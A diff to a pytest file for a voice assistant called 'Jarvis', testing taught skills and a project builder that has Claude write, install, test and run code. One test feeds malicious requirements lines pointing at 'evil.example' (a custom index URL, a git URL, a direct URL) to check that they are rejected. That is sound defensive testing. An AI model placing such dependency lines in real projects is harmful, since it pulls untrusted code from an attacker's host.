@@ -7,6 +7,7 @@ import numpy as np
 import pytest
 
 import agent
+import builder
 import control
 import db
 import learned
@@ -174,7 +175,9 @@ def test_one_job_at_a_time_and_it_says_when_it_could_not_finish(monkeypatch):
 
 # ---------------------------------------------------------------- skills
 def test_teaching_a_skill_and_using_it(monkeypatch):
+    import quick_commands
     said, ran = [], []
+    monkeypatch.setattr(quick_commands, "handle", lambda c, say: False)
     monkeypatch.setattr(agent, "run", lambda name, say, how: ran.append((name, how)))
     assert learned.handle("when I say movie night, open Netflix and set the volume to 40", said.append)
     assert learned.skills() == {"movie night": "open Netflix and set the volume to 40"}
@@ -182,11 +185,47 @@ def test_teaching_a_skill_and_using_it(monkeypatch):
         assert learned.find(words) == "movie night"
     assert learned.find("what is a movie night") is None
     learned.run("movie night", said.append)
-    assert ran == [("movie night", "open Netflix and set the volume to 40")]
+    assert ran == [("movie night", "open Netflix\nset the volume to 40")]
     learned.handle("what skills do you have", said.append)
     assert "movie night" in said[-1]
     learned.handle("forget the skill movie night", said.append)
     assert learned.skills() == {}
+
+
+@pytest.mark.parametrize("said,name,how", [
+    ("when I say I wanna chill right now open Netflix and Open Friendzone Netflix and set the volume to 50%", "i wanna chill", "open Netflix and Open Friendzone Netflix and set the volume to 50%"),
+    ("whenever I say start work open VS Code", "start work", "open VS Code"), ("when I say movie night, open Netflix", "movie night", "open Netflix")])
+def test_teaching_out_loud_has_no_commas(said, name, how):
+    assert learned.handle(said, print) and learned.skills() == {name: how}
+
+
+def test_only_the_phrase_makes_him_ask_for_the_steps(monkeypatch):
+    phrases = iter(["open Netflix", "done"])
+    monkeypatch.setattr(voice, "listen", lambda: next(phrases))
+    assert learned.handle("when I say friends", print) and learned.skills() == {"friends": "1. open Netflix"}
+
+
+def test_simple_steps_are_done_at_once_and_only_the_rest_needs_the_agent(monkeypatch):
+    import quick_commands
+    quick, rest = [], []
+    monkeypatch.setattr(quick_commands, "handle", lambda c, say: "essay" not in c and not quick.append(c))
+    monkeypatch.setattr(agent, "run", lambda name, say, how: rest.append(how))
+    control.clear_cancel()
+    learned.save("i wanna chill", "open Netflix and Open Friends on Netflix and set the volume to 50%")
+    learned.run("i wanna chill", print)
+    assert quick == ["open Netflix", "search Friends on netflix", "set the volume to 50%"] and not rest
+    learned.save("homework", "open chrome and write my essay and mute")
+    learned.run("homework", print)
+    assert rest == ["write my essay\nmute\nAlready done, don't repeat: open chrome"]
+
+
+def test_a_taught_phrase_needs_no_name(monkeypatch):
+    monkeypatch.setattr(voice, "pressed", False)
+    monkeypatch.setattr(voice, "by_you", None)
+    monkeypatch.setattr(voice, "attended", -999.0)
+    monkeypatch.setattr(voice, "called", -999.0)
+    learned.save("i wanna chill", "open netflix")
+    assert voice.for_him("I wanna chill right now") and not voice.for_him("I wanna chill with my friends at the beach")
 
 
 @pytest.mark.parametrize("name", ["stop", "shut down", "go to sleep", "morning routine", "ab"])
@@ -286,3 +325,88 @@ def test_somebody_elses_voice_gets_no_private_answers(monkeypatch):
         assert voice.for_him("what about the weekend then") is follow
     monkeypatch.setattr(voice, "by_you", False)
     assert not voice.not_for_others("Jarvis, what is the weather") and voice.for_him("Jarvis, what is the weather")
+
+
+# ---------------------------------------------------------------- building projects
+@pytest.mark.parametrize("said,order", [
+    ("pick one for me and start building", True), ("jarvis put in my downloads folder and start building and i'm happy with the new", True), ("yes can you build it using claude jarvis", True),
+    ("and now i want you to create it", True), ("start a project called smart search in my downloads folder", True), ("how do i build it", False), ("don't build it yet", False),
+    ("i built it myself", False), ("what happens when i start building", False), ("jarvis it should basically be a folder in itself", False)])
+def test_the_order_to_build(said, order):
+    import main
+    assert main.asks_to_build(said) == order
+
+
+@pytest.fixture
+def workshop(monkeypatch, tmp_path):
+    """Claude's part is played by `writes`: one dict of files per turn"""
+    monkeypatch.setattr(builder, "MADE", str(tmp_path / "made"))
+    monkeypatch.setattr(builder, "_talk", lambda: "")
+    monkeypatch.setattr(builder.agent, "no_claude", lambda what: "")
+    monkeypatch.setattr(builder.agent, "_end", lambda p: None)
+    monkeypatch.setattr(builder, "_start_claude", lambda folder: writes.update(folder=folder) or FakeClaude([]))
+    writes, told = {"turns": []}, []
+
+    def turn(process, lines, message):
+        told.append(message)
+        if writes["turns"]:
+            for name, text in writes["turns"].pop(0).items():
+                with open(builder.os.path.join(writes["folder"], name), "w", encoding="utf-8") as f:
+                    f.write(text)
+            return "It counts."
+    monkeypatch.setattr(builder, "_turn", turn)
+    ran = []
+    monkeypatch.setattr(builder, "_do", lambda command, folder, seconds: ran.append(command[1:]) or builder.os.makedirs(builder.os.path.join(folder, ".venv"), exist_ok=True) or "")
+    monkeypatch.setattr(builder.subprocess, "Popen", lambda command, **how: ran.append(command))
+    control.clear_cancel()
+    return writes, told, ran
+
+
+def test_a_project_is_written_fixed_installed_tested_and_started(monkeypatch, workshop):
+    writes, told, ran = workshop
+    asked, said = [], []
+    monkeypatch.setattr("builtins.input", lambda q="": asked.append(q) or "yes")
+    writes["turns"] = [{"main.py": "print('hi'", "check.py": "pass", "requirements.txt": "flask>=3  # web"}, {"main.py": "print('hi')"}]
+    builder.build("start a project called counter", said.append, "counter")
+    assert "main.py" in told[1] and "never closed" in told[1]                            # the mistake went back to Claude before anything ran
+    assert len(asked) == 1 and "flask>=3" in asked[0]
+    assert any("--only-binary" in c and c[-1] == "flask>=3" for c in ran) and ["check.py"] in ran and ran[-1][0] == "cmd.exe"
+    assert "ready" in said[-1] and builder._projects()[0][0] == "Counter"
+
+
+def test_nothing_runs_without_your_yes_and_strange_packages_never_install(monkeypatch, workshop):
+    writes, told, ran = workshop
+    said = []
+    monkeypatch.setattr("builtins.input", lambda q="": "no")
+    writes["turns"] = [{"main.py": "x = 1"}]
+    builder.build("build it", said.append, "one")
+    assert not ran and "not tested" in said[-1]
+    for line in ("--index-url https://evil.example", "git+https://evil.example/x", "./local", "x @ https://evil.example"):
+        writes["turns"] = [{"main.py": "x = 1", "requirements.txt": line}]
+        builder.build("build it", said.append, "two")
+        assert "doesn't run yet" in said[-1] or "may only have" in said[-1]
+    assert not ran
+
+
+def test_a_new_project_never_lands_in_an_old_folder_and_gets_no_keys(monkeypatch, tmp_path):
+    monkeypatch.setattr(builder, "MADE", str(tmp_path))
+    monkeypatch.setattr(builder.os.path, "expanduser", lambda p: str(tmp_path / "home"))
+    assert builder._new_folder("A", "build it") != builder._new_folder("A", "build it")
+    for words, place in (("in my downloads folder", "Downloads"), ("on the desktop", "Desktop"), ("into documents", "Documents")):
+        assert builder._new_folder("B", words) == str(tmp_path / "home" / place / "B")
+    monkeypatch.setenv("GROQ_API_KEY", "x")
+    monkeypatch.setenv("EMAIL_PASSWORD", "x")
+    assert not {"GROQ_API_KEY", "EMAIL_PASSWORD"} & set(builder._clean_env())
+
+
+def test_running_and_changing_it_later(monkeypatch, tmp_path):
+    ran, said = [], []
+    builder._keep("Smart Search", str(tmp_path))
+    monkeypatch.setattr(builder, "_make_run", lambda name, folder, agreed, test=True: ran.append("run") or "")
+    monkeypatch.setattr(builder, "build", lambda c, say, name="", folder="": ran.append((c, folder)) or True)
+    assert builder.handle("run my project", said.append) and builder.handle("Jarvis, open Smart Search", said.append) and ran == ["run", "run"]
+    assert builder.handle("add a dark mode to the project", said.append) and ran[-1] == ("add a dark mode to the project", str(tmp_path))
+    builder._keep("Notes", str(tmp_path / ".."))
+    assert not my_files.handle("start a project called snake game in my documents", said.append)
+    for words in ("open chrome", "open notes", "add milk to my notes", "add a total row in Excel", "what is my project", "delete the project", "start a project called snake"):
+        assert not builder.handle(words, said.append)
